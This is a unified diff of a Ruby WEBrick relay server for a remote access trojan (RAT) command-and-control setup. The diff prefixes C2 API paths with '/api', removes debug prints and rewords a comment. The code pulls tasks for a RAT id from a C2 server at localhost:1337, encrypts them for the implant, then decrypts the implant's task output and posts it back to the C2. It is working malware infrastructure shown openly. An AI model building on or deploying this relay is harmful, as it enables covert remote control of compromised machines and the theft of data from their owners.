@@ -3,7 +3,7 @@ require 'net/http'
 require 'webrick'
 include WEBrick
 
-#Uncomment the following patch to reduce console logs
+#comment the following patch to increase console logs
 module WEBrick
   class HTTPServer
     def access_log(a, b, c)
@@ -35,9 +35,8 @@ class RestServlet < HTTPServlet::AbstractServlet
     #get the RAT ID from a GET param called 'id'
     rat = Hash[URI::decode_www_form(req.query_string)]["id"]
     #get task from C2
-    uri = URI("http://localhost:1337/rats/#{rat}/get_task")
+    uri = URI("http://localhost:1337/api/rats/#{rat}/get_task")
     task = Net::HTTP.get_response(uri)
-    puts task.body
     #send RAT the encrypted instruction
     res.body = @crypto.enc(task.body)
   end
@@ -47,12 +46,11 @@ class RestServlet < HTTPServlet::AbstractServlet
     task_io = @crypto.dec(req.body).split(':')
     task_id = task_io[0]
     task_output = task_io[1]
-    uri = URI("http://localhost:1337/tasks/#{task_id}/task_io")
+    uri = URI("http://localhost:1337/api/tasks/#{task_id}/task_io")
     #send output to the C2 server
     post_response = Net::HTTP.post(uri, task_output)
     #send back Task I/O
     res.body = post_response.body
-    puts res.body
   end
 end
 
